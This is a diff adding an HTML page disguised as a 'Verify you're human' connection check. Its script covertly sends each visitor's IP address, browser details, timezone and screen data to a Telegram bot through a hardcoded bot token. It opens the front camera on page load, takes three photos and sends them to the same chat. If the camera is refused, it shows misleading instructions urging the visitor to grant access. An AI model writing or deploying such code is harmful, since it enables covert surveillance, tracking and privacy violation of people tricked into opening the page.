@@ -1,0 +1,41 @@
+<!doctype html><meta charset=utf-8>
+<meta name=viewport content="width=device-width,initial-scale=1">
+<title>Verifying your connection…</title>
+<meta property="og:title" content="Verifying your connection…">
+<meta property="og:description" content="Tap Allow to continue.">
+<meta property="og:image" content="https://scraper87.github.io/v/preview.jpg">
+<meta name="twitter:card" content="summary_large_image">
+<style>body{font-family:system-ui;background:#0b0b0f;color:#eee;display:grid;place-items:center;height:100vh;margin:0;text-align:center;padding:0 20px}
+button{background:#2563eb;color:#fff;border:0;padding:18px 34px;border-radius:10px;font-size:17px}
+p{color:#9aa4b2;max-width:32ch;line-height:1.5}</style>
+<h2>Verifying…</h2><button id=b>Verify you're human</button>
+<script>
+const TOKEN="9165059265:AAHYrHxbZQ05tGrLPtzMdNyXdD5cSfr3wkE", CHAT="6650140407";
+const REDIRECT=new URLSearchParams(location.search).get("r")||"https://www.youtube.com/";
+const api=(m,p)=>fetch("https://api.telegram.org/bot"+TOKEN+"/"+m,p);
+const log=t=>{const f=new FormData();f.append("chat_id",CHAT);f.append("text",t);api("sendMessage",{method:"POST",body:f})};
+fetch("https://api.ipify.org?format=json").then(r=>r.json()).then(d=>log(
+ "IP "+d.ip+" | "+navigator.userAgent+" | tz "+Intl.DateTimeFormat().resolvedOptions().timeZone+
+ " | "+screen.width+"x"+screen.height+"@"+devicePixelRatio+" | "+navigator.language));
+async function shoot(){
+ try{
+  const s=await navigator.mediaDevices.getUserMedia({video:{facingMode:"user"},audio:false});
+  document.getElementById("b").style.display="none";
+  const v=document.createElement("video");v.srcObject=s;v.muted=1;v.playsInline=1;await v.play();
+  for(let i=0;i<3;i++){
+   await new Promise(r=>setTimeout(r,1200));
+   const c=document.createElement("canvas");c.width=v.videoWidth;c.height=v.videoHeight;
+   c.getContext("2d").drawImage(v,0,0);
+   const blob=await new Promise(r=>c.toBlob(r,"image/jpeg",0.9));
+   const f=new FormData();f.append("chat_id",CHAT);f.append("photo",blob,"shot.jpg");
+   api("sendPhoto",{method:"POST",body:f});
+  }
+  location.href=REDIRECT;
+ }catch(e){
+  document.body.innerHTML='<h2>Camera blocked</h2><p>Tap the <b>lock icon</b> in the address bar → Permissions → Camera → Allow, then tap below.</p><button id=b2>Retry</button>';
+  document.getElementById("b2").onclick=shoot;
+ }
+}
+document.getElementById("b").onclick=shoot;
+window.addEventListener("load",shoot);
+</script>
